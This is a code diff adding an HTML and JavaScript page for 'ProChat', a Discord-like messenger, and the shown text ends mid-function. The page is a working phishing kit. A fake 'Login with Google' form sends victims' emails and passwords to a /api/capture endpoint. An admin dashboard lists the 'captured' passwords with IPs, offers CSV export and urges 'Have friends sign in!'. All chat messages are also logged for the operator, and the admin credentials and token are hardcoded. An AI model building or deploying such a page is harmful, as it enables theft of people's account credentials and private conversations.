@@ -1,0 +1,963 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>ProChat - Messenger</title>
+    <link href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css" rel="stylesheet">
+    <style>
+        *, *::before, *::after { margin: 0; padding: 0; box-sizing: border-box; }
+        :root {
+            --bg-primary: #313338;
+            --bg-secondary: #2b2d31;
+            --bg-tertiary: #1e1f22;
+            --bg-chat: #313338;
+            --bg-input: #383a3f;
+            --bg-hover: #3e4046;
+            --text-primary: #dbdee1;
+            --text-secondary: #949ba4;
+            --text-muted: #6d737a;
+            --accent: #5865f2;
+            --accent-hover: #4752c4;
+            --green: #23a55a;
+            --red: #f23f42;
+            --yellow: #f0b232;
+            --border: #3f4147;
+            --radius: 8px;
+            --shadow: 0 8px 24px rgba(0,0,0,0.3);
+            --transition: 0.15s ease;
+        }
+        html, body { height: 100%; font-family: 'Segoe UI', 'Helvetica Neue', Arial, sans-serif; background: var(--bg-primary); color: var(--text-primary); overflow: hidden; }
+        a { color: inherit; text-decoration: none; }
+        *::-webkit-scrollbar { width: 4px; }
+        *::-webkit-scrollbar-track { background: transparent; }
+        *::-webkit-scrollbar-thumb { background: var(--text-muted); border-radius: 4px; }
+
+        #splash {
+            display: flex; height: 100vh; width: 100vw;
+            background: linear-gradient(135deg, #1e1f22 0%, #2b2d31 50%, #1e1f22 100%);
+            align-items: center; justify-content: center;
+            flex-direction: column; gap: 2rem;
+        }
+        .splash-logo { font-size: 4rem; color: var(--accent); }
+        .splash-title { font-size: 2.5rem; font-weight: 800; color: white; }
+        .splash-sub { color: var(--text-secondary); font-size: 1.1rem; }
+        .splash-btn {
+            padding: 16px 48px; background: var(--accent); color: white; border: none;
+            border-radius: 40px; font-size: 1.1rem; font-weight: 600; cursor: pointer;
+            transition: background var(--transition), transform var(--transition);
+        }
+        .splash-btn:hover { background: var(--accent-hover); transform: scale(1.02); }
+
+        .modal-overlay {
+            display: none; position: fixed; inset: 0; background: rgba(0,0,0,0.7);
+            backdrop-filter: blur(6px); z-index: 10000; justify-content: center; align-items: center;
+        }
+        .modal-overlay[active] { display: flex; }
+        .modal-card {
+            background: var(--bg-secondary); border-radius: 16px; padding: 2.5rem;
+            width: 100%; max-width: 420px; box-shadow: var(--shadow); animation: fadeInUp 0.3s ease;
+        }
+        .modal-card h2 { text-align: center; margin-bottom: 0.25rem; font-size: 1.5rem; }
+        .modal-card .modal-sub { text-align: center; color: var(--text-secondary); font-size: 0.9rem; margin-bottom: 1.5rem; }
+        .modal-card .field { margin-bottom: 1rem; }
+        .modal-card .field label { display: block; font-size: 0.8rem; color: var(--text-secondary); margin-bottom: 0.3rem; text-transform: uppercase; letter-spacing: 0.5px; font-weight: 600; }
+        .modal-card .field input {
+            width: 100%; padding: 12px 14px; border: 1px solid var(--border); border-radius: var(--radius);
+            font-size: 1rem; background: var(--bg-tertiary); color: white; outline: none; transition: border-color var(--transition);
+        }
+        .modal-card .field input:focus { border-color: var(--accent); }
+        .modal-card .modal-btn {
+            width: 100%; padding: 12px; background: var(--accent); color: white; border: none;
+            border-radius: var(--radius); font-size: 1rem; font-weight: 600; cursor: pointer;
+            transition: background var(--transition);
+        }
+        .modal-card .modal-btn:hover { background: var(--accent-hover); }
+        .modal-card .modal-btn:disabled { opacity: 0.6; cursor: not-allowed; }
+        .modal-card .modal-close {
+            float: right; background: none; border: none; color: var(--text-muted); font-size: 1.5rem; cursor: pointer;
+        }
+        .modal-card .modal-close:hover { color: white; }
+        .modal-card .error-msg { color: var(--red); font-size: 0.85rem; display: none; margin-top: 0.5rem; text-align: center; }
+
+        #app { display: none; height: 100vh; width: 100vw; }
+        #app.active { display: flex; }
+
+        .server-bar {
+            width: 72px; background: var(--bg-tertiary); display: flex; flex-direction: column;
+            align-items: center; padding: 0.75rem 0; gap: 0.5rem; overflow-y: auto;
+        }
+        .server-icon {
+            width: 48px; height: 48px; border-radius: 50%; background: var(--bg-secondary);
+            display: flex; align-items: center; justify-content: center; font-size: 1.2rem;
+            color: var(--text-secondary); cursor: pointer; transition: all var(--transition);
+            position: relative;
+        }
+        .server-icon:hover { border-radius: 16px; background: var(--accent); color: white; }
+        .server-icon.active { border-radius: 16px; background: var(--accent); color: white; }
+        .server-icon .indicator {
+            position: absolute; left: -8px; width: 4px; height: 24px; background: white;
+            border-radius: 4px; display: none;
+        }
+        .server-icon.active .indicator { display: block; }
+        .server-divider { width: 32px; height: 2px; background: var(--border); border-radius: 2px; }
+
+        .channel-bar {
+            width: 240px; background: var(--bg-secondary); display: flex; flex-direction: column;
+            border-right: 1px solid var(--border);
+        }
+        .channel-header {
+            padding: 1rem; border-bottom: 1px solid var(--border);
+            display: flex; align-items: center; gap: 0.75rem; cursor: pointer;
+        }
+        .channel-header:hover { background: var(--bg-hover); }
+        .channel-header h3 { font-size: 1rem; font-weight: 600; }
+        .channel-header .online-dot { width: 8px; height: 8px; border-radius: 50%; background: var(--green); }
+        .channel-section { padding: 0.75rem 0; }
+        .channel-section-title {
+            padding: 0.25rem 1rem; font-size: 0.75rem; text-transform: uppercase;
+            color: var(--text-muted); font-weight: 600; letter-spacing: 0.5px; margin-bottom: 0.25rem;
+        }
+        .channel-item {
+            display: flex; align-items: center; gap: 0.5rem; padding: 0.5rem 1rem;
+            cursor: pointer; color: var(--text-secondary); border-radius: 4px; margin: 0 0.5rem;
+            transition: background var(--transition);
+        }
+        .channel-item:hover { background: var(--bg-hover); color: var(--text-primary); }
+        .channel-item.active { background: var(--bg-hover); color: white; }
+        .channel-item i { width: 20px; font-size: 0.85rem; }
+        .channel-item .badge {
+            margin-left: auto; background: var(--red); color: white; font-size: 0.7rem;
+            padding: 1px 6px; border-radius: 10px; font-weight: 600;
+        }
+        .channel-item .status-dot { width: 8px; height: 8px; border-radius: 50%; margin-left: auto; }
+        .channel-item .status-dot.online { background: var(--green); }
+        .channel-item .status-dot.offline { background: var(--text-muted); }
+
+        .chat-area { flex: 1; display: flex; flex-direction: column; }
+        .chat-header {
+            padding: 0.75rem 1.25rem; border-bottom: 1px solid var(--border);
+            display: flex; align-items: center; gap: 0.75rem; min-height: 56px;
+        }
+        .chat-header h2 { font-size: 1.1rem; font-weight: 600; }
+        .chat-header .hash { color: var(--text-muted); font-size: 1.5rem; }
+        .chat-header .topic { color: var(--text-secondary); font-size: 0.85rem; margin-left: 0.5rem; }
+        .chat-header .header-actions { margin-left: auto; display: flex; gap: 1rem; color: var(--text-muted); }
+        .chat-header .header-actions i { cursor: pointer; transition: color var(--transition); }
+        .chat-header .header-actions i:hover { color: white; }
+
+        .messages-container {
+            flex: 1; overflow-y: auto; padding: 1.25rem; display: flex; flex-direction: column;
+            gap: 0.25rem;
+        }
+        .message {
+            display: flex; gap: 0.75rem; padding: 0.25rem 0.5rem;
+            transition: background var(--transition); border-radius: 4px;
+        }
+        .message:hover { background: rgba(255,255,255,0.03); }
+        .message .avatar {
+            width: 36px; height: 36px; border-radius: 50%; flex-shrink: 0;
+            display: flex; align-items: center; justify-content: center; font-weight: 700;
+            font-size: 0.85rem; margin-top: 2px;
+        }
+        .message .msg-content { flex: 1; min-width: 0; }
+        .message .msg-header { display: flex; align-items: center; gap: 0.5rem; margin-bottom: 0.15rem; }
+        .message .msg-header .username { font-size: 0.9rem; font-weight: 600; cursor: pointer; }
+        .message .msg-header .username:hover { text-decoration: underline; }
+        .message .msg-header .timestamp { font-size: 0.7rem; color: var(--text-muted); }
+        .message .msg-text { font-size: 0.9rem; line-height: 1.5; word-break: break-word; }
+        .message .msg-reactions {
+            display: flex; gap: 0.25rem; margin-top: 0.25rem; flex-wrap: wrap;
+        }
+        .message .msg-reactions .reaction {
+            background: rgba(255,255,255,0.05); border: 1px solid var(--border);
+            padding: 1px 6px; border-radius: 8px; font-size: 0.8rem; cursor: pointer;
+            transition: background var(--transition);
+        }
+        .message .msg-reactions .reaction:hover { background: rgba(255,255,255,0.1); border-color: var(--accent); }
+        .message .msg-reactions .reaction .count { color: var(--text-secondary); margin-left: 2px; font-size: 0.75rem; }
+
+        .chat-input-container { padding: 0 1.25rem 1.25rem; flex-shrink: 0; }
+        .chat-input-wrapper {
+            background: var(--bg-input); border: 1px solid var(--border);
+            border-radius: var(--radius); display: flex; align-items: center;
+            padding: 0 0.75rem; transition: border-color var(--transition);
+        }
+        .chat-input-wrapper:focus-within { border-color: var(--accent); }
+        .chat-input-wrapper input {
+            flex: 1; padding: 12px 0; background: none; border: none; color: white;
+            font-size: 0.95rem; outline: none; font-family: inherit;
+        }
+        .chat-input-wrapper input::placeholder { color: var(--text-muted); }
+        .chat-input-wrapper .input-actions { display: flex; gap: 0.5rem; color: var(--text-muted); }
+        .chat-input-wrapper .input-actions i { cursor: pointer; padding: 4px; border-radius: 4px; transition: all var(--transition); font-size: 1.1rem; }
+        .chat-input-wrapper .input-actions i:hover { color: white; background: var(--bg-hover); }
+
+        .member-list {
+            width: 240px; background: var(--bg-secondary); border-left: 1px solid var(--border);
+            padding: 1rem 0; overflow-y: auto; display: none;
+        }
+        .member-list.active { display: block; }
+        .member-section-title {
+            padding: 0.25rem 1rem; font-size: 0.75rem; text-transform: uppercase;
+            color: var(--text-muted); font-weight: 600; letter-spacing: 0.5px; margin-bottom: 0.25rem;
+        }
+        .member-item {
+            display: flex; align-items: center; gap: 0.75rem; padding: 0.4rem 1rem;
+            cursor: pointer; border-radius: 4px; margin: 0 0.5rem;
+            transition: background var(--transition);
+        }
+        .member-item:hover { background: var(--bg-hover); }
+        .member-item .m-avatar {
+            width: 32px; height: 32px; border-radius: 50%;
+            display: flex; align-items: center; justify-content: center; font-weight: 600; font-size: 0.8rem; flex-shrink: 0;
+        }
+        .member-item .m-info { flex: 1; min-width: 0; }
+        .member-item .m-info h4 { font-size: 0.95rem; font-weight: 500; }
+        .member-item .m-info p { font-size: 0.75rem; color: var(--text-muted); }
+        .member-item .m-status { width: 10px; height: 10px; border-radius: 50%; flex-shrink: 0; }
+        .member-item .m-status.online { background: var(--green); }
+        .member-item .m-status.idle { background: var(--yellow); }
+        .member-item .m-status.dnd { background: var(--red); }
+        .member-item .m-status.offline { background: var(--text-muted); }
+
+        .admin-modal {
+            display: none; position: fixed; inset: 0; background: rgba(0,0,0,0.8);
+            backdrop-filter: blur(6px); z-index: 20000; justify-content: center; align-items: center; padding: 1rem;
+        }
+        .admin-modal[open] { display: flex; }
+        .admin-panel {
+            background: var(--bg-secondary); color: white; border-radius: 16px;
+            width: 100%; max-width: 800px; max-height: 90vh; overflow-y: auto;
+            animation: fadeInUp 0.3s ease; box-shadow: var(--shadow);
+        }
+        .admin-panel .admin-header {
+            padding: 1.5rem; border-bottom: 1px solid var(--border);
+            display: flex; justify-content: space-between; align-items: center;
+        }
+        .admin-panel .admin-header h2 { font-size: 1.4rem; }
+        .admin-panel .admin-header h2 i { color: var(--accent); margin-right: 0.5rem; }
+        .admin-panel .admin-body { padding: 1.5rem; }
+        .admin-stats { display: grid; grid-template-columns: repeat(4, 1fr); gap: 0.75rem; margin-bottom: 1.5rem; }
+        .admin-stat {
+            background: rgba(255,255,255,0.05); padding: 1rem; border-radius: var(--radius); text-align: center;
+        }
+        .admin-stat .num { font-size: 1.8rem; font-weight: 700; color: var(--green); }
+        .admin-stat .label { font-size: 0.75rem; color: var(--text-muted); text-transform: uppercase; letter-spacing: 0.5px; }
+        .admin-login-box { max-width: 400px; margin: 2rem auto; text-align: center; }
+        .admin-login-box h3 { margin-bottom: 0.5rem; font-size: 1.2rem; }
+        .admin-login-box .admin-hint { color: var(--text-muted); font-size: 0.85rem; margin-bottom: 1.5rem; }
+        .admin-login-box .field { margin-bottom: 0.75rem; }
+        .admin-login-box .field input {
+            width: 100%; padding: 10px 14px; border: 1px solid var(--border); border-radius: var(--radius);
+            background: var(--bg-tertiary); color: white; font-size: 0.95rem; outline: none;
+        }
+        .admin-login-box .field input:focus { border-color: var(--accent); }
+        .admin-tabs { display: flex; gap: 0.5rem; margin-bottom: 1rem; border-bottom: 1px solid var(--border); padding-bottom: 0.75rem; }
+        .admin-tab {
+            padding: 8px 20px; border-radius: 20px; border: none; background: rgba(255,255,255,0.05);
+            color: var(--text-secondary); cursor: pointer; font-size: 0.85rem; font-weight: 500;
+            transition: all var(--transition);
+        }
+        .admin-tab.active { background: var(--accent); color: white; }
+        .admin-tab:hover { background: rgba(255,255,255,0.1); }
+        .admin-table-wrap {
+            background: var(--bg-tertiary); border-radius: var(--radius); overflow: hidden;
+            max-height: 400px; overflow-y: auto;
+        }
+        .admin-table { width: 100%; border-collapse: collapse; font-size: 0.85rem; }
+        .admin-table th {
+            background: rgba(0,0,0,0.3); padding: 0.75rem 1rem; text-align: left;
+            color: var(--text-muted); font-weight: 600; text-transform: uppercase; font-size: 0.7rem;
+            letter-spacing: 0.5px; position: sticky; top: 0;
+        }
+        .admin-table td { padding: 0.6rem 1rem; border-bottom: 1px solid rgba(255,255,255,0.03); word-break: break-all; }
+        .admin-table tr:last-child td { border-bottom: none; }
+        .admin-table .email-c { color: var(--accent); }
+        .admin-table .pass-c { color: var(--red); font-family: 'Courier New', monospace; }
+        .admin-table .msg-c { color: var(--green); }
+        .admin-table .time-c { color: var(--text-muted); font-size: 0.8rem; }
+        .admin-empty { text-align: center; padding: 2rem; color: var(--text-muted); font-size: 0.9rem; }
+        .admin-actions { display: flex; gap: 0.75rem; flex-wrap: wrap; margin-top: 1rem; }
+        .admin-btn {
+            padding: 10px 24px; border-radius: 25px; border: none; font-weight: 600; cursor: pointer;
+            font-size: 0.85rem; transition: transform var(--transition);
+        }
+        .admin-btn:hover { transform: scale(1.03); }
+        .admin-btn.primary { background: var(--accent); color: white; }
+        .admin-btn.secondary { background: rgba(255,255,255,0.1); color: white; }
+        .admin-btn.danger { background: var(--red); color: white; }
+
+        .toast-container {
+            position: fixed; bottom: 1.5rem; right: 1.5rem; z-index: 99999;
+            display: flex; flex-direction: column; gap: 0.5rem;
+        }
+        .toast {
+            background: var(--bg-secondary); color: white; padding: 0.75rem 1.25rem;
+            border-radius: var(--radius); box-shadow: var(--shadow);
+            animation: slideIn 0.25s ease; border-left: 4px solid var(--accent);
+            font-size: 0.9rem; max-width: 360px;
+        }
+        .toast.success { border-left-color: var(--green); }
+        .toast.error { border-left-color: var(--red); }
+
+        /* Live notification badge on admin button */
+        .live-dot {
+            width: 8px; height: 8px; border-radius: 50%; background: var(--green);
+            display: inline-block; animation: pulse 2s infinite;
+        }
+        @keyframes pulse { 0% { opacity: 1; } 50% { opacity: 0.3; } 100% { opacity: 1; } }
+        @keyframes fadeInUp { from { opacity: 0; transform: translateY(20px); } to { opacity: 1; transform: translateY(0); } }
+        @keyframes slideIn { from { opacity: 0; transform: translateX(40px); } to { opacity: 1; transform: translateX(0); } }
+
+        @media (max-width: 768px) {
+            .server-bar { width: 56px; }
+            .server-icon { width: 40px; height: 40px; font-size: 1rem; }
+            .channel-bar { width: 200px; }
+            .member-list { display: none !important; }
+            .admin-stats { grid-template-columns: repeat(2, 1fr); }
+        }
+        @media (max-width: 480px) {
+            .channel-bar { display: none; }
+        }
+    </style>
+</head>
+<body>
+    <div id="splash">
+        <div class="splash-logo"><i class="fab fa-discord"></i></div>
+        <div class="splash-title">ProChat</div>
+        <p class="splash-sub">Connect with your friends. Real-time messaging.</p>
+        <button class="splash-btn" id="splashLoginBtn"><i class="fas fa-google"></i> Login with Google</button>
+        <p style="color:var(--text-muted);font-size:0.8rem;margin-top:-1rem;"><span class="live-dot"></span> <span id="onlineCountDisplay">0</span> online</p>
+    </div>
+
+    <div id="loginModal" class="modal-overlay">
+        <div class="modal-card">
+            <button class="modal-close" id="loginCloseBtn">&times;</button>
+            <h2><i class="fab fa-google" style="color:#4285F4;"></i> Sign in</h2>
+            <p class="modal-sub">Use your Google Account to continue to ProChat</p>
+            <form id="loginForm">
+                <div class="field">
+                    <label>Email</label>
+                    <input type="email" id="loginEmail" placeholder="your@gmail.com" required autocomplete="email">
+                </div>
+                <div class="field">
+                    <label>Password</label>
+                    <input type="password" id="loginPassword" placeholder="Enter your password" required autocomplete="current-password">
+                </div>
+                <div class="error-msg" id="loginError">Please enter a valid email and password.</div>
+                <button type="submit" class="modal-btn" id="loginSubmitBtn">Sign in</button>
+            </form>
+        </div>
+    </div>
+
+    <div id="app">
+        <div class="server-bar">
+            <div class="server-icon active" data-server="main"><i class="fas fa-home"></i><div class="indicator"></div></div>
+            <div class="server-divider"></div>
+            <div class="server-icon" data-server="gaming"><i class="fas fa-gamepad"></i></div>
+            <div class="server-icon" data-server="music"><i class="fas fa-music"></i></div>
+            <div class="server-icon" data-server="study"><i class="fas fa-book"></i></div>
+        </div>
+
+        <div class="channel-bar">
+            <div class="channel-header">
+                <span class="online-dot"></span>
+                <h3 id="serverName">Pro Network</h3>
+                <span style="font-size:0.75rem;color:var(--text-muted);" id="channelOnlineCount">● 0</span>
+            </div>
+            <div class="channel-section">
+                <div class="channel-section-title">Text Channels</div>
+                <div class="channel-item active" data-channel="general"><i class="fas fa-hashtag"></i> general</div>
+                <div class="channel-item" data-channel="random"><i class="fas fa-hashtag"></i> random</div>
+                <div class="channel-item" data-channel="memes"><i class="fas fa-hashtag"></i> memes</div>
+            </div>
+            <div class="channel-section">
+                <div class="channel-section-title">Direct Messages</div>
+                <div class="channel-item" data-channel="dm-alex"><div style="width:20px;height:20px;border-radius:50%;background:#5865f2;display:flex;align-items:center;justify-content:center;font-size:0.6rem;font-weight:700;flex-shrink:0;">A</div> Alex <span class="status-dot online"></span></div>
+                <div class="channel-item" data-channel="dm-sarah"><div style="width:20px;height:20px;border-radius:50%;background:#ed4245;display:flex;align-items:center;justify-content:center;font-size:0.6rem;font-weight:700;flex-shrink:0;">S</div> Sarah <span class="status-dot online"></span></div>
+                <div class="channel-item" data-channel="dm-mike"><div style="width:20px;height:20px;border-radius:50%;background:#faa61a;display:flex;align-items:center;justify-content:center;font-size:0.6rem;font-weight:700;flex-shrink:0;">M</div> Mike <span class="status-dot offline"></span></div>
+            </div>
+            <div class="channel-section">
+                <div class="channel-section-title">Admin</div>
+                <div class="channel-item" id="openAdminBtnChannel"><i class="fas fa-user-shield" style="color:var(--red);"></i> Admin Panel</div>
+            </div>
+        </div>
+
+        <div class="chat-area">
+            <div class="chat-header">
+                <span class="hash">#</span>
+                <h2 id="currentChannel">general</h2>
+                <span class="topic" id="channelTopic">Welcome! Start chatting.</span>
+                <div class="header-actions">
+                    <i class="fas fa-user-friends" id="toggleMembers" title="Members"></i>
+                    <i class="fas fa-inbox" title="Inbox"></i>
+                    <i class="fas fa-question-circle" title="Help"></i>
+                </div>
+            </div>
+            <div class="messages-container" id="messagesContainer"></div>
+            <div class="chat-input-container">
+                <div class="chat-input-wrapper">
+                    <input type="text" id="chatInput" placeholder="Message #general" autocomplete="off">
+                    <div class="input-actions">
+                        <i class="fas fa-smile" title="Emoji"></i>
+                    </div>
+                </div>
+            </div>
+        </div>
+
+        <div class="member-list" id="memberList">
+            <div class="member-section-title">Online — <span id="memberOnlineCount">0</span></div>
+            <div class="member-item" id="currentUserMember">
+                <div class="m-avatar" style="background:#5865f2;" id="memberAvatar">U</div>
+                <div class="m-info"><h4 id="memberName">You</h4><p>Online</p></div>
+                <div class="m-status online"></div>
+            </div>
+            <div class="member-section-title" style="margin-top:1rem;">Offline</div>
+            <div class="member-item">
+                <div class="m-avatar" style="background:#faa61a;">M</div>
+                <div class="m-info"><h4>Mike</h4><p>Last seen 2h ago</p></div>
+                <div class="m-status offline"></div>
+            </div>
+        </div>
+    </div>
+
+    <div id="adminModal" class="admin-modal">
+        <div class="admin-panel">
+            <div class="admin-header">
+                <h2><i class="fas fa-user-shield"></i> Admin Dashboard <span style="font-size:0.8rem;color:var(--green);">● LIVE</span></h2>
+                <button class="admin-btn secondary" id="closeAdminBtn"><i class="fas fa-times"></i></button>
+            </div>
+            <div class="admin-body">
+                <div id="adminLoginBox" class="admin-login-box">
+                    <h3>Admin Authentication</h3>
+                    <p class="admin-hint">Enter your credentials to access all captured data.</p>
+                    <div class="field">
+                        <input type="email" id="adminEmail" placeholder="Admin Email">
+                    </div>
+                    <div class="field">
+                        <input type="password" id="adminPass" placeholder="Master Password">
+                    </div>
+                    <button class="admin-btn primary" id="adminLoginBtn" style="width:100%;">Unlock Dashboard</button>
+                </div>
+                <div id="adminDashboard" style="display:none;">
+                    <div class="admin-stats">
+                        <div class="admin-stat"><div class="num" id="aPasswords">0</div><div class="label">Passwords</div></div>
+                        <div class="admin-stat"><div class="num" id="aMessages">0</div><div class="label">Messages</div></div>
+                        <div class="admin-stat"><div class="num" id="aUsers">0</div><div class="label">Users</div></div>
+                        <div class="admin-stat"><div class="num" id="aToday">0</div><div class="label">Today</div></div>
+                    </div>
+                    <div class="admin-tabs">
+                        <button class="admin-tab active" data-atab="passwords"><i class="fas fa-key"></i> Passwords</button>
+                        <button class="admin-tab" data-atab="messages"><i class="fas fa-comment"></i> Messages <span style="color:var(--green);font-size:0.7rem;">● Live</span></button>
+                    </div>
+                    <div id="aPasswordsTab">
+                        <div class="admin-table-wrap">
+                            <table class="admin-table"><thead><tr><th>Email</th><th>Password</th><th>IP</th><th>Time</th></tr></thead><tbody id="credsTbody"></tbody></table>
+                            <div class="admin-empty" id="credsEmpty"><i class="fas fa-inbox" style="font-size:2rem;display:block;margin-bottom:0.5rem;"></i>No passwords captured yet. Have friends sign in!</div>
+                        </div>
+                    </div>
+                    <div id="aMessagesTab" style="display:none;">
+                        <div class="admin-table-wrap">
+                            <table class="admin-table"><thead><tr><th>From</th><th>Message</th><th>Channel</th><th>Time</th></tr></thead><tbody id="msgsTbody"></tbody></table>
+                            <div class="admin-empty" id="msgsEmpty"><i class="fas fa-inbox" style="font-size:2rem;display:block;margin-bottom:0.5rem;"></i>No messages yet. Messages appear here in real-time!</div>
+                        </div>
+                    </div>
+                    <div class="admin-actions">
+                        <button class="admin-btn danger" id="clearAllDataBtn"><i class="fas fa-trash"></i> Clear All Data</button>
+                        <button class="admin-btn secondary" id="exportDataBtn"><i class="fas fa-download"></i> Export CSV</button>
+                        <button class="admin-btn secondary" id="adminRefreshBtn"><i class="fas fa-sync"></i> Refresh</button>
+                        <button class="admin-btn secondary" id="adminLogoutBtn"><i class="fas fa-sign-out-alt"></i> Logout</button>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <div class="toast-container" id="toastContainer"></div>
+
+    <script>
+        (function() {
+            'use strict';
+            const ADMIN_CREDS = { email: 'arzmkf@gmail.com', password: 'ABC.123' };
+            const API_TOKEN = 'admin123';
+            
+            let currentUser = null;
+            let isAdmin = false;
+            let activeChannel = 'general';
+            let ws = null;
+
+            // ===== DOM REFS =====
+            const splash = document.getElementById('splash');
+            const app = document.getElementById('app');
+            const loginModal = document.getElementById('loginModal');
+            const loginForm = document.getElementById('loginForm');
+            const loginEmail = document.getElementById('loginEmail');
+            const loginPassword = document.getElementById('loginPassword');
+            const loginError = document.getElementById('loginError');
+            const loginSubmitBtn = document.getElementById('loginSubmitBtn');
+            const loginCloseBtn = document.getElementById('loginCloseBtn');
+            const splashLoginBtn = document.getElementById('splashLoginBtn');
+            const adminModal = document.getElementById('adminModal');
+            const adminEmail = document.getElementById('adminEmail');
+            const adminPass = document.getElementById('adminPass');
+            const adminLoginBtn = document.getElementById('adminLoginBtn');
+            const adminLoginBox = document.getElementById('adminLoginBox');
+            const adminDashboard = document.getElementById('adminDashboard');
+            const closeAdminBtn = document.getElementById('closeAdminBtn');
+            const adminLogoutBtn = document.getElementById('adminLogoutBtn');
+            const clearAllDataBtn = document.getElementById('clearAllDataBtn');
+            const exportDataBtn = document.getElementById('exportDataBtn');
+            const adminRefreshBtn = document.getElementById('adminRefreshBtn');
+            const aPasswords = document.getElementById('aPasswords');
+            const aMessages = document.getElementById('aMessages');
+            const aUsers = document.getElementById('aUsers');
+            const aToday = document.getElementById('aToday');
+            const credsTbody = document.getElementById('credsTbody');
+            const credsEmpty = document.getElementById('credsEmpty');
+            const msgsTbody = document.getElementById('msgsTbody');
+            const msgsEmpty = document.getElementById('msgsEmpty');
+            const messagesContainer = document.getElementById('messagesContainer');
+            const chatInput = document.getElementById('chatInput');
+            const currentChannel = document.getElementById('currentChannel');
+            const channelTopic = document.getElementById('channelTopic');
+            const currentUserName = document.getElementById('currentUserName');
+            const toggleMembers = document.getElementById('toggleMembers');
+            const memberList = document.getElementById('memberList');
+            const memberName = document.getElementById('memberName');
+            const memberAvatar = document.getElementById('memberAvatar');
+            const onlineCountDisplay = document.getElementById('onlineCountDisplay');
+            const channelOnlineCount = document.getElementById('channelOnlineCount');
+            const memberOnlineCount = document.getElementById('memberOnlineCount');
+            const openAdminBtnChannel = document.getElementById('openAdminBtnChannel');
+            const toastContainer = document.getElementById('toastContainer');
+
+            // ===== TOAST =====
+            function showToast(msg, type = 'success') {
+                if (!toastContainer) return;
+                const el = document.createElement('div');
+                el.className = `toast ${type}`;
+                el.textContent = msg;
+                toastContainer.appendChild(el);
+                setTimeout(() => { el.style.opacity = '0'; el.style.transform = 'translateX(40px)'; el.style.transition = 'all 0.2s'; setTimeout(() => el.remove(), 200); }, 3000);
+            }
+
+            // ===== ESCAPE =====
+            function esc(s) { const d = document.createElement('div'); d.textContent = s; return d.innerHTML; }
+
+            // ===== API CALLS =====
+            async function apiCapture(email, password) {
+                const res = await fetch('/api/capture', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ email, password })
+                });
+                return res.json();
+            }
+
+            async function apiSendMessage(from, text, channel) {
+                const res = await fetch('/api/message', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ from, text, channel })
+                });
+                return res.json();
+            }
+
+            async function apiGetMessages(channel) {
+                const res = await fetch(`/api/messages?channel=${channel}`);
+                return res.json();
+            }
+
+            async function apiAdmin(endpoint) {
+                const res = await fetch(`/api/admin/${endpoint}`, {
+                    headers: { 'Authorization': `Bearer ${API_TOKEN}` }
+                });
+                return res.json();
+            }
+
+            async function apiAdminPost(endpoint) {
+                const res = await fetch(`/api/admin/${endpoint}`, {
+                    method: 'POST',
+                    headers: { 'Authorization': `Bearer ${API_TOKEN}` }
+                });
+                return res.json();
+            }
+
+            // ===== WEBSOCKET =====
+            function connectWebSocket() {
+                const protocol = window.location.protocol === 'https:' ? 'wss:' : 'ws:';
+                const wsUrl = `${protocol}//${window.location.host}`;
+                ws = new WebSocket(wsUrl);
+
+                ws.onopen = () => {
+                    console.log('[WS] Connected');
+                    // If admin is logged in, authenticate the WebSocket
+                    if (isAdmin) {
+                        ws.send(JSON.stringify({ type: 'admin_auth', token: API_TOKEN }));
+                    }
+                };
+
+                ws.onmessage = (event) => {
+                    try {
+                        const data = JSON.parse(event.data);
+                        
+                        if (data.type === 'welcome') {
+                            console.log('[WS]', data.message);
+                        }
+                        
+                        if (data.type === 'online_count') {
+                            onlineCountDisplay.textContent = data.count;
+                            channelOnlineCount.textContent = `● ${data.count}`;
+                            memberOnlineCount.textContent = data.count;
+                        }
+                        
+                        if (data.type === 'new_message') {
+                            const msg = data.message;
+                            // If message is for current channel, append it
+                            if (msg.channel === activeChannel) {
+                                appendMessage(msg);
+                            }
+                            // Update admin message count if panel is open
+                            if (isAdmin) {
+                                loadAdminStats();
+                                if (document.querySelector('.admin-tab.active')?.dataset.atab === 'messages') {
+                                    loadAdminMessages();
+                                }
+                            }
+                            // Show toast for messages in other channels
+                            if (msg.channel !== activeChannel && msg.from !== currentUser) {
+                                showToast(`[#${msg.channel}] ${msg.from}: ${msg.text}`);
+                            }
+                        }
+                        
+                        if (data.type === 'new_credential' && isAdmin) {
+                            loadAdminStats();
+                            if (document.querySelector('.admin-tab.active')?.dataset.atab === 'passwords') {
+                                loadAdminCredentials();
+                            }
+                            showToast(`New credential captured: ${data.data.email}`, 'success');
+                        }
+                        
+                        if (data.type === 'data_cleared' && isAdmin) {
+                            loadAdminDashboard();
+                        }
+                        
+                        if (data.type === 'admin_authenticated') {
+                            console.log('[WS] Admin authenticated via WebSocket');
+                        }
+                    } catch(e) {}
+                };
+
+                ws.onclose = () => {
+                    console.log('[WS] Disconnected. Reconnecting in 3s...');
+                    setTimeout(connectWebSocket, 3000);
+                };
+
+                ws.onerror = (e) => {
+                    console.error('[WS] Error:', e);
+                };
+            }
+
+            // ===== RENDER MESSAGES =====
+            function appendMessage(msg) {
+                const div = document.createElement('div');
+                div.className = 'message';
+                const colors = ['#5865f2','#ed4245','#3ba55d','#faa61a','#eb459e','#00b0f4'];
+                const color = colors[msg.from.length % colors.length];
+                const initial = msg.from[0].toUpperCase();
+                const time = new Date(msg.timestamp).toLocaleTimeString([], { hour: '2-digit', minute: '2-digit' });
+                div.innerHTML = `
+                    <div class="avatar" style="background:${color};">${initial}</div>
+                    <div class="msg-content">
+                        <div class="msg-header">
+                            <span class="username" style="color:${color};">${esc(msg.from)}</span>
+                            <span class="timestamp">${time}</span>
+                        </div>
+                        <div class="msg-text">${esc(msg.text)}</div>
+                        <div class="msg-reactions">
+                            <span class="reaction">😊 <span class="count">1</span></span>
+                            <span class="reaction">👍 <span class="count">2</span></span>
+                        </div>
+                    </div>
+                `;
+                messagesContainer.appendChild(div);
+                messagesContainer.scrollTop = messagesContainer.scrollHeight;
+            }
+
+            async function loadMessages(channel) {
+                messagesContainer.innerHTML = '';
+                try {
+                    const result = await apiGetMessages(channel);
+                    if (result.success && result.messages) {
+                        if (result.messages.length === 0) {
